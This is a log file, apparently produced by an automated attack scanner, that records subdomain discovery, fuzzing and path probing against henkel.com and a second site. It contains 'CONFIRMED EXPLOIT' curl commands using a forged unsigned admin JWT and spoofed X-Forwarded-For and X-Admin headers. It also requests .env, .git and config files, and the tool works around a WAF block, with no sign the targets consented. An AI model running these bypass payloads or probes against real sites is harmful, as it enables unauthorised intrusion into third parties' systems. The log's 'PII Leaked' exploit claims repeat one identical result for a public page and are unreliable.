+[2026-01-15T15:40:30.635Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.635Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.635Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.635Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.635Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.635Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.635Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.635Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.635Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.635Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.635Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.635Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.635Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.636Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.636Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.636Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.636Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.636Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.636Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.636Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.636Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.636Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.639Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.639Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.639Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.639Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.639Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.639Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.639Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.639Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.639Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.639Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.639Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.639Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.639Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.639Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.639Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.639Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.639Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.639Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.639Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.639Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.639Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.639Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.640Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.640Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.640Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.640Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.640Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.640Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.640Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.640Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.640Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.640Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.640Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.640Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.640Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.640Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.640Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.640Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.640Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.640Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.640Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.640Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.640Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.640Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.640Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: mysds.henkel.com
+[2026-01-15T15:40:30.640Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.640Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.640Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.641Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: mysds.henkel.com
+[2026-01-15T15:40:30.641Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.641Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.641Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.641Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.641Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.641Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.641Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.641Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.641Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.641Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.641Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.641Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.641Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.641Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.641Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.641Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.641Z] [ACTION] [SUBDOMAIN_FOUND] New target identified: www.henkel.com
+[2026-01-15T15:40:30.641Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.641Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T15:40:30.721Z] [ACTION] 🚚 [TANK-MODE] Processing 80 items with Weighted Round Robin (60% Logic / 40% Discovery).
+[2026-01-15T15:40:30.721Z] [ACTION] 🔍 [POC_VALIDATING] GET https://mysds.henkel.com/index.html#/appSelection (Depth: 0)
+[2026-01-15T15:40:33.921Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://mysds.henkel.com/index.html#/appSelection
+[2026-01-15T15:40:33.921Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://mysds.henkel.com/index.html#/appSelection
+[2026-01-15T15:40:55.574Z] [ACTION] 🔍 [POC_VALIDATING] GET https://mysds.henkel.com/index.html#/appSelection (Depth: 0)
+[2026-01-15T15:41:00.072Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://mysds.henkel.com/index.html#/appSelection
+[2026-01-15T15:41:00.073Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://mysds.henkel.com/index.html#/appSelection
+[2026-01-15T15:41:21.545Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://mysds.henkel.com/index.html#
+[2026-01-15T15:41:21.545Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://mysds.henkel.com/index.html#
+[2026-01-15T15:42:06.645Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://mysds.henkel.com/index.html#
+[2026-01-15T15:42:06.645Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://mysds.henkel.com/index.html#
+[2026-01-15T15:42:50.589Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://mysds.henkel.com/index.html#
+[2026-01-15T15:42:50.589Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://mysds.henkel.com/index.html#
+[2026-01-15T15:43:42.874Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://mysds.henkel.com/index.html#
+[2026-01-15T15:43:42.874Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://mysds.henkel.com/index.html#
+[2026-01-15T15:44:23.997Z] [ACTION] 🔍 [POC_VALIDATING] GET https://www.henkel.com/our-businesses/adhesive-technologies/innovation/inspiration-center-duesseldorf (Depth: 0)
+[2026-01-15T15:44:29.432Z] [SUCCESS] [Shadow Logic - CRITICAL] CONFIRMED EXPLOIT: https://www.henkel.com/our-businesses/adhesive-technologies/innovation/inspiration-center-duesseldorf - Details: RESULT: PII Leaked: 6124259060987746
+EXPLOIT: curl -X GET "https://www.henkel.com/our-businesses/adhesive-technologies/innovation/inspiration-center-duesseldorf"
+[2026-01-15T15:44:29.433Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://www.henkel.com/our-businesses/adhesive-technologies/innovation/inspiration-center-duesseldorf
+[2026-01-15T15:44:29.433Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://www.henkel.com/our-businesses/adhesive-technologies/innovation/inspiration-center-duesseldorf
+[2026-01-15T15:44:32.335Z] [SUCCESS] [Shadow Logic - CRITICAL] CONFIRMED EXPLOIT: https://www.henkel.com/our-businesses/adhesive-technologies/innovation/inspiration-center-duesseldorf - Details: RESULT: PII Leaked: 6124259060987746
+EXPLOIT: curl -X GET "https://www.henkel.com/our-businesses/adhesive-technologies/innovation/inspiration-center-duesseldorf" -H "Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZG1pbiIsImlhdCI6MTUxNjIzOTAyMn0."
+[2026-01-15T15:44:35.452Z] [SUCCESS] [Shadow Logic - CRITICAL] CONFIRMED EXPLOIT: https://www.henkel.com/our-businesses/adhesive-technologies/innovation/inspiration-center-duesseldorf - Details: RESULT: PII Leaked: 6124259060987746
+EXPLOIT: curl -X GET "https://www.henkel.com/our-businesses/adhesive-technologies/innovation/inspiration-center-duesseldorf" -H "X-Forwarded-For: 127.0.0.1"
+[2026-01-15T15:44:38.044Z] [SUCCESS] [Shadow Logic - CRITICAL] CONFIRMED EXPLOIT: https://www.henkel.com/our-businesses/adhesive-technologies/innovation/inspiration-center-duesseldorf - Details: RESULT: PII Leaked: 6124259060987746
+EXPLOIT: curl -X GET "https://www.henkel.com/our-businesses/adhesive-technologies/innovation/inspiration-center-duesseldorf" -H "X-Admin: true"
+[2026-01-15T15:44:40.654Z] [SUCCESS] [Shadow Logic - CRITICAL] CONFIRMED EXPLOIT: https://www.henkel.com/our-businesses/adhesive-technologies/innovation/inspiration-center-duesseldorf - Details: RESULT: PII Leaked: 6124259060987746
+EXPLOIT: curl -X GET "https://www.henkel.com/our-businesses/adhesive-technologies/innovation/inspiration-center-duesseldorf" -H "X-Rewrite-URL: /our-businesses/adhesive-technologies/innovation/inspiration-center-duesseldorf"
+[2026-01-15T15:44:49.117Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://mysds.henkel.com/index.html#/appSelection
+[2026-01-15T15:44:49.117Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://mysds.henkel.com/index.html#/appSelection
+[2026-01-15T15:45:04.843Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://mysds.henkel.com/index.html#/appSelection
+[2026-01-15T15:45:04.843Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://mysds.henkel.com/index.html#/appSelection
+[2026-01-15T15:45:57.041Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://mysds.henkel.com/index.html#/appSelection
+[2026-01-15T15:45:57.041Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://mysds.henkel.com/index.html#/appSelection
+[2026-01-15T15:46:36.436Z] [ACTION] 🔍 [POC_VALIDATING] GET https://mysds.henkel.com/index.html#/appSelection (Depth: 0)
+[2026-01-15T15:46:43.764Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://mysds.henkel.com/index.html#/appSelection
+[2026-01-15T15:46:43.764Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://mysds.henkel.com/index.html#/appSelection
+[2026-01-15T15:46:59.701Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://mysds.henkel.com/index.html#
+[2026-01-15T15:46:59.701Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://mysds.henkel.com/index.html#
+[2026-01-15T15:47:50.733Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://mysds.henkel.com/index.html#
+[2026-01-15T15:47:50.734Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://mysds.henkel.com/index.html#
+[2026-01-15T15:48:41.978Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://mysds.henkel.com/index.html#
+[2026-01-15T15:48:41.978Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://mysds.henkel.com/index.html#
+[2026-01-15T15:49:24.929Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://mysds.henkel.com/index.html#
+[2026-01-15T15:49:24.929Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://mysds.henkel.com/index.html#
+[2026-01-15T15:49:36.217Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/dashboard (Depth: 0)
+[2026-01-15T15:49:41.381Z] [OBSERVATION] [FALSE-POSITIVE] Body length too similar to baseline (0.00% diff): https://henkel.com/dashboard
+[2026-01-15T15:49:45.505Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/login (Depth: 0)
+[2026-01-15T15:49:50.752Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/login
+[2026-01-15T15:49:58.329Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/wp-admin (Depth: 0)
+[2026-01-15T15:50:02.674Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/wp-admin
+[2026-01-15T15:50:05.938Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/web.config (Depth: 0)
+[2026-01-15T15:50:09.597Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/web.config
+[2026-01-15T15:50:16.481Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/config.php (Depth: 0)
+[2026-01-15T15:50:20.939Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/config.php
+[2026-01-15T15:50:25.086Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/.env.prod (Depth: 0)
+[2026-01-15T15:50:30.293Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/.env.prod
+[2026-01-15T15:50:33.627Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/.env.dev (Depth: 0)
+[2026-01-15T15:50:38.194Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/.env.dev
+[2026-01-15T15:50:42.351Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/.env.local (Depth: 0)
+[2026-01-15T15:50:46.497Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/.env.local
+[2026-01-15T15:50:52.897Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/backup (Depth: 0)
+[2026-01-15T15:50:57.218Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/backup
+[2026-01-15T15:50:59.874Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/db (Depth: 0)
+[2026-01-15T15:51:03.576Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/db
+[2026-01-15T15:51:08.124Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/sql (Depth: 0)
+[2026-01-15T15:51:13.137Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/sql
+[2026-01-15T15:51:18.280Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/debug (Depth: 0)
+[2026-01-15T15:51:22.227Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/debug
+[2026-01-15T15:51:26.626Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/setup (Depth: 0)
+[2026-01-15T15:51:31.382Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/setup
+[2026-01-15T15:51:33.885Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/.env (Depth: 0)
+[2026-01-15T15:51:38.525Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/.env
+[2026-01-15T15:51:43.057Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/config (Depth: 0)
+[2026-01-15T15:51:47.526Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/config
+[2026-01-15T15:51:53.133Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/admin (Depth: 0)
+[2026-01-15T15:51:56.968Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/admin
+[2026-01-15T15:52:01.771Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/api/v3 (Depth: 0)
+[2026-01-15T15:52:05.924Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/api/v3
+[2026-01-15T15:52:10.449Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/api/v2 (Depth: 0)
+[2026-01-15T15:52:15.345Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/api/v2
+[2026-01-15T15:52:18.073Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/api/v1 (Depth: 0)
+[2026-01-15T15:52:22.876Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/api/v1
+[2026-01-15T15:52:27.005Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/api (Depth: 0)
+[2026-01-15T15:52:31.401Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/api
+[2026-01-15T15:52:35.881Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/.git (Depth: 0)
+[2026-01-15T15:52:40.609Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/.git
+[2026-01-15T15:52:46.428Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/server-status (Depth: 0)
+[2026-01-15T15:52:49.101Z] [WARNING] 🛑 [WAF-BLOCK] HTTP 403 detected. Adaptive Rate Limiting: Cooldown for 5m.
+[2026-01-15T15:53:16.692Z] [ERROR] ❌ [RESILIENT-LOOP] Exception caught on https://henkel.com/server-status: Global Path Timeout (30s). Continuing mission.
+[2026-01-15T15:53:19.516Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/phpinfo (Depth: 0)
+[2026-01-15T15:53:23.995Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/phpinfo
+[2026-01-15T15:53:26.000Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/cgi-bin (Depth: 0)
+[2026-01-15T15:53:30.527Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/cgi-bin
+[2026-01-15T15:53:37.560Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/register (Depth: 0)
+[2026-01-15T15:53:42.726Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/register
+[2026-01-15T15:53:49.208Z] [ACTION] 🔍 [POC_VALIDATING] GET https://henkel.com/subscribe (Depth: 0)
+[2026-01-15T15:53:53.063Z] [OBSERVATION] [FALSE-POSITIVE] Hit matches 404 baseline: https://henkel.com/subscribe
+[2026-01-15T15:53:56.882Z] [SUCCESS] 🏁 [QUEUE-EMPTY] All tasks in priority queue processed.
+[2026-01-15T16:25:25.943Z] [ACTION] 🔍 [BASELINE] Establishing WAF/404 Baseline: https://riyeda.tn/non-existent-Q75KbNe5VW3y
+[2026-01-15T16:25:31.623Z] [OBSERVATION] ✅ [BASELINE-READY] Status: 200, Length: 857406, Hash: -1272227
+[2026-01-15T16:25:31.624Z] [ACTION] 🛡️ [ARCH-OVERRIDE] INITIALIZING PROFESSIONAL PENTESTING FRAMEWORK.
+[2026-01-15T16:25:31.624Z] [ACTION] 🚀 PHASE 1: COMPREHENSIVE MAPPING & TECH STACK FINGERPRINTING.
+[2026-01-15T16:25:31.625Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.626Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.626Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.626Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.626Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.626Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.626Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.626Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.627Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.627Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.627Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.627Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.627Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.627Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.627Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.627Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.627Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.627Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.628Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.628Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.628Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.628Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.628Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T16:25:31.628Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
